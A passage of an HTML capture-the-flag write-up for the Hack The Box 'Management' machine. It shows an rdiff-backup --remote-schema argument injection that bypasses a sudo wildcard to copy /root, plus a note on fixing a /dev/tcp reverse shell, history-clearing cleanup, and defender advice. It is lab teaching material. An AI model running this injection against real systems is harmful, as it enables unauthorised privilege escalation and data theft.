+    (root) NOPASSWD: /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only *</div>
+      <div class="cmd"><span class="p">$</span><code>rdiff-backup \
+  --remote-schema "sudo /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only --restrict-path %s" \
+  backup /::/root /tmp/root_backup</code><button class="copy">COPY</button></div>
+      <div class="out">Using rdiff-backup schema: sudo /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only --restrict-path /
+-----------------------------------------------------------------
+Detaching fs object ... mirroring /root → /tmp/root_backup</div>
+    </div>
+  </div>
+  <div class="why rv"><b class="bt">WHY IT WORKS</b><p>Sudo's trailing <code>*</code> permits any appended args. Locations parse as <code>hostname::path</code>, so <code>/::/root</code> means hostname <code>/</code>, path <code>/root</code>. The client substitutes that hostname into the schema's <code>%s</code> — spawning the root server with a second <code>--restrict-path /</code> that <em>overrides</em> the <code>/opt/backup</code> jail. Last option wins; the whole filesystem is now readable by the root-owned server, which happily mirrors <code>/root</code> into owen-owned <code>/tmp/root_backup</code>.</p></div>
+  <div class="gotcha rv"><b class="bt">⚠ GOTCHA</b><p>You can't just type the override yourself — sudo matches the fixed prefix, so the injection must ride in via <code>--remote-schema</code>. Use a <em>fresh</em> destination dir or rdiff-backup tries an increment against metadata that doesn't exist. And <code>read-only</code> restrict-mode is fine: we only need to read.</p></div>
+</section>
+
+<section id="root" class="phase" style="--pc:#facc15" data-pwn="100">
+  <div class="ph rv"><span class="hex">0x05</span><h2>ROOT</h2></div>
+  <p class="lead rv">No root shell required — the root-owned backup server did the privileged read for us. Flag sits in the mirror, world-readable to its new owner.</p>
+  <div class="term target rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">owen@management: /tmp</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="p">$</span><code>ls -la /tmp/root_backup</code><button class="copy">COPY</button></div>
+      <div class="out">drwxr-xr-x  owen owen  ...  .
+-r--------  1 root root   33  ...  root.txt
+drwxr-xr-x  owen owen  ...  rdiff-backup-data</div>
+      <div class="cmd"><span class="p">$</span><code>cat /tmp/root_backup/root.txt</code><button class="copy">COPY</button></div>
+      <div class="out"><span class="flag">🔒 ROOT FLAG — REDACTED (32 HEX CHARS)</span></div>
+    </div>
+  </div>
+  <div class="why rv"><b class="bt">WHY IT WORKS</b><p>Privilege escalation ≠ shell. A root process constrained only by a bypassable path filter is a file-read primitive — and on HTB, file-read of <code>/root/root.txt</code> is the win condition. GG.</p></div>
+</section>
+
+<section id="debug" class="phase" style="--pc:#9aa7b8" data-pwn="100">
+  <div class="ph rv"><span class="hex">0xE7</span><h2>DEBUG LOG</h2></div>
+  <p class="lead rv">Every wall hit on the way to root, with the exact error and the fix that broke through.</p>
+  <div class="err rv"><span class="etag">E1</span><span class="ctx">Reverse shell payload sent through the PoC died instantly.</span>
+    <code class="exact">Syntax error: Bad fd number</code>
+    <p class="fix"><b>FIX: wrap the payload in bash -c "..." — /dev/tcp is a bash feature and the gadget executes via /bin/sh (dash). Forcing bash makes the redirect legal.</b></p></div>
+  <div class="err rv"><span class="etag">E2</span><span class="ctx">Tried to compile a Java keystore dumper to crack keystore.jceks on-box.</span>
+    <code class="exact">javac: command not found</code>
+    <p class="fix"><b>FIX: abandon the keystore path entirely — minimal JRE, and it's a dead end anyway. The live credentials are in GLPI's config_db.php, not OpenAM's keystore.</b></p></div>
+  <div class="err rv"><span class="etag">E3</span><span class="ctx">Poked at owen's home directory as the openam service user.</span>
+    <code class="exact">ls: cannot open directory '/home/owen': Permission denied</code>
+    <p class="fix"><b>FIX: not a permissions puzzle — it's a credential puzzle. Decrypt GLPI's reversible LDAP bind secret and SSH in as owen instead of fighting local perms.</b></p></div>
+</section>
+
+<section id="opsec" class="phase" style="--pc:#fb923c" data-pwn="100">
+  <div class="ph rv"><span class="hex">0x0P</span><h2>OPSEC</h2></div>
+  <p class="lead rv">Leave the box cleaner than you found it. Lab discipline is a habit, not an afterthought.</p>
+  <div class="term target rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">owen@management: cleanup</span><span class="badge">TARGET</span></div>
+    <div class="tbody">
+      <div class="cmd"><span class="p">$</span><code>rm -rf /tmp/root_backup</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="p">$</span><code>history -c</code><button class="copy">COPY</button></div>
+      <div class="cmd"><span class="p">$</span><code>exit</code><button class="copy">COPY</button></div>
+    </div>
+  </div>
+  <div class="term kali rv">
+    <div class="thead"><span class="dot d1"></span><span class="dot d2"></span><span class="dot d3"></span><span class="ttitle">kali@c1ph3r5t0rm: teardown</span><span class="badge">ATTACK BOX</span></div>
+    <div class="tbody">
+      <div class="out"># Ctrl+C the nc listener</div>
+      <div class="cmd"><span class="p">$</span><code>sudo sed -i '/management.htb/d' /etc/hosts</code><button class="copy">COPY</button></div>
+    </div>
+  </div>
+  <div class="why rv"><b class="bt">SCOPE REMINDERS</b><p>Authorized HTB lab instance only. No persistence planted, no real user data touched, no lateral movement beyond scope. Recovered credentials belong to the lab and are never reused elsewhere. Delete the root mirror when done — it's a full copy of /root sitting in /tmp.</p></div>
+</section>
+
+<section id="intel" class="phase" style="--pc:#facc15" data-pwn="100">
+  <div class="ph rv"><span class="hex">0xFF</span><h2>INTEL / TAKEAWAYS</h2></div>
+  <ol class="tak rv">
+    <li>Incomplete patches breed sibling CVEs. When a fix whitelists one parameter, fuzz every parameter in the same family — <code>jato.pageSession</code> was patched, <code>jato.clientSession</code> was forgotten.</li>
+    <li>TLS certificates are attack-surface leaks. Two certs handed us both vhosts — always read CN/SAN on every SSL port.</li>
+    <li>Reversible ≠ hashed. Any secret an app must replay (LDAP binds, API keys) is decryptable once you hold the key — hunt the config and the keyfile together.</li>
+    <li>Sudo wildcards + last-option-wins parsers = policy bypass. <code>--remote-schema</code> turned the client into an argument injector; treat trailing <code>*</code> in sudoers as a vulnerability.</li>
+    <li>Follow the credential chain, not the shiniest file. Java RMI ports and the OpenAM keystore were rabbit holes; GLPI's plaintext config was the door.</li>
+    <li>Echo gadgets beat blind payloads. Command-in-header, output-in-body turned post-exploitation enumeration into one request per question.</li>
+  </ol>
+  <div class="why rv"><b class="bt">DEFENDER NOTES</b><p>Upgrade OpenAM to ≥ 16.0.6. Alert on <code>jato.clientSession</code> in query strings and unexpected <code>cmd</code> headers hitting <code>/openam/ui/PWResetUserValidation</code>. Replace sudo wildcards with exact argument lists or a root wrapper script. Store app secrets in a vault, not beside the ciphertext.</p></div>
+  <p class="note rv">Sources: <a href="https://medium.com/@z9mohamed74/management-htb-write-up-dd7aedb4ad15" target="_blank" rel="noopener">reference write-up (z9mohamed74)</a> · <a href="https://github.com/infernosalex/CVE-2026-33439-Python-PoC" target="_blank" rel="noopener">PoC repository</a> · <a href="https://github.com/advisories/GHSA-2cqq-rpvq-g5qj" target="_blank" rel="noopener">GHSA-2cqq-rpvq-g5qj</a> · <a href="https://nvd.nist.gov/vuln/detail/CVE-2026-33439" target="_blank" rel="noopener">NVD</a></p>
+</section>
+
+</main>
+
+<footer>
+<pre class="ascii" aria-hidden="true">
+ ██████╗  ██████╗
+██╔════╝ ██╔════╝
+██║  ███╗██║  ███╗
+██║   ██║██║   ██║
+╚██████╔╝╚██████╔╝
+ ╚═════╝  ╚═════╝
+</pre>
+  <p class="fline">MANAGEMENT · HACK THE BOX · USER 🔒 · ROOT 🔒</p>
+  <p class="fdisc">All flag values are intentionally redacted (white blocks, lock-prefixed) and never published. This work was performed against an authorized Hack The Box lab instance for educational purposes. Terminal outputs in this reference run are transcribed from the cited public write-up; secrets may differ per instance.</p>
+  <p class="fline">WRITEUP BY C1PH3R5T0RM · AFFILIATED WITH SudoC4T</p>
+  <p class="fsig">STAY STEALTHY. STAY CURIOUS. 🏴</p>
+</footer>
+
+<div id="fx">
+  <button id="fxToggle" aria-expanded="false">⚙ FX CALIBRATION</button>
+  <div class="fx-body">
+    <div class="fx-row"><label for="fxSpeed">RAIN SPEED <span id="fxSpeedVal"></span></label><input type="range" id="fxSpeed" min="0.2" max="3" step="0.1"></div>
+    <div class="fx-row"><label for="fxDensity">RAIN DENSITY <span id="fxDensityVal"></span></label><input type="range" id="fxDensity" min="10" max="26" step="1"></div>
+    <div class="fx-row"><label for="fxScan">SCANLINES</label><input type="checkbox" id="fxScan"></div>
+    <div class="fx-row"><label for="fxFlicker">CRT FLICKER</label><input type="checkbox" id="fxFlicker"></div>
+    <div class="fx-row"><label for="fxGlow">GLOW</label><input type="checkbox" id="fxGlow"></div>
+    <button id="fxReset">RESET DEFAULTS</button>
+  </div>
+</div>
+<button id="btt" title="Back to top" aria-label="Back to top">▲</button>
+
+<script>
+(function(){
+"use strict";
+var $=function(s){return document.querySelector(s)},$$=function(s){return Array.prototype.slice.call(document.querySelectorAll(s))};
+var RM=window.matchMedia&&matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+/* ---- FX state (persisted) ---- */
+var FXKEY='c1ph3r5t0rm_fx_v1',DEF={speed:1,size:16,scan:true,flicker:true,glow:true},fx={};
+for(var k in DEF)fx[k]=DEF[k];
+try{var saved=JSON.parse(localStorage.getItem(FXKEY)||'{}');for(var k2 in saved)if(k2 in fx)fx[k2]=saved[k2];}catch(e){}
+function saveFX(){try{localStorage.setItem(FXKEY,JSON.stringify(fx))}catch(e){}}
+
+/* ---- Matrix rain ---- */
+var cv=$('#rain'),cx=cv.getContext('2d'),W,H,cols,drops=[],last=0,raf=null;
+var GLYPHS='アイウエオカキクケコサシスセソタチツテト0123456789ABCDEF<>/|=+*#$';
+function staticRain(){cx.font=fx.size+'px monospace';for(var i=0;i<cols;i++)for(var j=0;j<3;j++){cx.fillStyle='rgba(0,255,65,'+(0.05+Math.random()*0.15).toFixed(2)+')';cx.fillText(GLYPHS[Math.random()*GLYPHS.length|0],i*fx.size,Math.random()*H);}}
+function rainResize(){W=cv.width=innerWidth;H=cv.height=innerHeight;cols=Math.ceil(W/fx.size);drops=[];for(var i=0;i<cols;i++)drops.push(Math.floor(Math.random()*-40));cx.fillStyle='#030706';cx.fillRect(0,0,W,H);if(RM)staticRain();}
+function frame(t){raf=requestAnimationFrame(frame);if(t-last<50/fx.speed)return;last=t;cx.fillStyle='rgba(3,7,6,0.10)';cx.fillRect(0,0,W,H);cx.font=fx.size+'px monospace';for(var i=0;i<cols;i++){var g=GLYPHS[Math.random()*GLYPHS.length|0];cx.fillStyle=Math.random()<0.06?'#22d3ee':'#00ff41';cx.globalAlpha=0.85;cx.fillText(g,i*fx.size,drops[i]*fx.size);cx.globalAlpha=1;if(drops[i]*fx.size>H&&Math.random()>0.975)drops[i]=0;drops[i]++;}}
+function applyFX(){
+  document.body.classList.toggle('no-scan',!fx.scan);
+  document.body.classList.toggle('flicker',fx.flicker&&!RM);
+  document.body.classList.toggle('glow',fx.glow);
+  $('#fxSpeed').value=fx.speed;$('#fxDensity').value=fx.size;
+  $('#fxScan').checked=fx.scan;$('#fxFlicker').checked=fx.flicker;$('#fxGlow').checked=fx.glow;
+  $('#fxSpeedVal').textContent=Number(fx.speed).toFixed(1)+'x';$('#fxDensityVal').textContent=fx.size+'px';
+  rainResize();
+}
+$('#fxSpeed').addEventListener('input',function(e){fx.speed=parseFloat(e.target.value);saveFX();applyFX()});
+$('#fxDensity').addEventListener('input',function(e){fx.size=parseInt(e.target.value,10);saveFX();applyFX()});
+$('#fxScan').addEventListener('change',function(e){fx.scan=e.target.checked;saveFX();applyFX()});
+$('#fxFlicker').addEventListener('change',function(e){fx.flicker=e.target.checked;saveFX();applyFX()});
+$('#fxGlow').addEventListener('change',function(e){fx.glow=e.target.checked;saveFX();applyFX()});
+$('#fxReset').addEventListener('click',function(){for(var k in DEF)fx[k]=DEF[k];saveFX();applyFX()});
+$('#fxToggle').addEventListener('click',function(){var open=$('#fx').classList.toggle('open');this.setAttribute('aria-expanded',open)});
+applyFX();
+if(!RM){raf=requestAnimationFrame(frame);document.addEventListener('visibilitychange',function(){if(document.hidden){cancelAnimationFrame(raf);raf=null}else if(!raf){last=0;raf=requestAnimationFrame(frame)}});}
+addEventListener('resize',rainResize);
+
+/* ---- Typewriter ---- */
+var PHRASES=['PRE-AUTH RCE → ROOT.','ONE WILDCARD TO RULE THEM ALL.','REVERSIBLE SECRETS ARE NOT SECRETS.','JATO NEVER DIES. IT JUST RENAMES PARAMETERS.'];
+var tEl=$('#type');
+if(RM){tEl.textContent=PHRASES[0];}
+else{var pi=0,ci=0,del=false;(function tick(){var p=PHRASES[pi];tEl.textContent=p.slice(0,ci);var d=del?26:52;if(!del&&ci===p.length){d=1700;del=true}else if(del&&ci===0){del=false;pi=(pi+1)%PHRASES.length;d=350}else{ci+=del?-1:1}setTimeout(tick,d)})();}
+
+/* ---- Scroll reveal ---- */
+var rvs=$$('.rv');
+if(RM||!('IntersectionObserver' in window)){rvs.forEach(function(e){e.classList.add('on')});}
+else{var ro=new IntersectionObserver(function(es){es.forEach(function(e){if(e.isIntersecting){e.target.classList.add('on');ro.unobserve(e.target)}})},{threshold:0.12});rvs.forEach(function(e){ro.observe(e)});}
+
+/* ---- Scrollspy + pwn meter ---- */
+var secs=$$('section[data-pwn]'),pwn=0;
+function setActive(id){$$('[data-spy]').forEach(function(a){a.classList.toggle('act',a.getAttribute('data-spy')===id)})}
+function setPwn(v){if(v>pwn){pwn=v;$('#pwnbar').style.width=v+'%';$('#pwnpct').textContent='PWN '+String(v).padStart(3,'0')+'%'+(v>=100?' · ROOTED 🏴':'');}}
+if('IntersectionObserver' in window){var so=new IntersectionObserver(function(es){es.forEach(function(e){if(e.isIntersecting){setActive(e.target.id);setPwn(parseInt(e.target.getAttribute('data-pwn'),10))}})},{rootMargin:'-40% 0px -55% 0px'});secs.forEach(function(s){so.observe(s)});}
+else{addEventListener('scroll',function(){var mid=innerHeight*0.5;secs.forEach(function(s){if(s.getBoundingClientRect().top<mid){setActive(s.id);setPwn(parseInt(s.getAttribute('data-pwn'),10))}})},{passive:true});}
+
+/* ---- Progress bar + back-to-top ---- */
+var prog=$('#progress'),btt=$('#btt');
+addEventListener('scroll',function(){var h=document.documentElement,p=h.scrollTop/Math.max(1,h.scrollHeight-h.clientHeight);prog.style.width=(p*100)+'%';btt.classList.toggle('show',h.scrollTop>600)},{passive:true});
+btt.addEventListener('click',function(){scrollTo({top:0,behavior:RM?'auto':'smooth'})});
+
+/* ---- Copy machinery (clipboard + fallback) ---- */
+function flash(btn,ok){var old=btn.getAttribute('data-label')||btn.textContent;btn.setAttribute('data-label',old);btn.textContent=ok?'COPIED':'FAILED';btn.classList.add(ok?'ok':'bad');setTimeout(function(){btn.textContent=old;btn.classList.remove('ok','bad')},1200)}
+function doCopy(text,btn){var fb=function(){var ta=document.createElement('textarea');ta.value=text;ta.style.position='fixed';ta.style.opacity='0';document.body.appendChild(ta);ta.select();var ok=false;try{ok=document.execCommand('copy')}catch(e){}ta.remove();flash(btn,ok)};if(navigator.clipboard&&window.isSecureContext){navigator.clipboard.writeText(text).then(function(){flash(btn,true)},fb)}else{fb()}}
+$$('.cmd .copy').forEach(function(b){b.addEventListener('click',function(){doCopy(b.closest('.cmd').querySelector('code').textContent,b)})});
+$('#copyAll').addEventListener('click',function(e){doCopy($('#chainCode').textContent,e.currentTarget)});
+
+/* ---- Downloads ---- */
+function dl(content,name,type){var blob=new Blob([content],{type:type}),a=document.createElement('a');a.href=URL.createObjectURL(blob);a.download=name;a.click();setTimeout(function(){URL.revokeObjectURL(a.href)},2000)}
+$('#dlPy').addEventListener('click',function(){dl($('#chainCode').textContent,'pwn_chain.py','text/x-python')});
+$('#dlOffline').addEventListener('click',function(){dl('<!DOCTYPE html>\n'+document.documentElement.outerHTML,'management-htb-c1ph3r5t0rm.html','text/html')});
+})();
+</script>
+</body>
+</html>
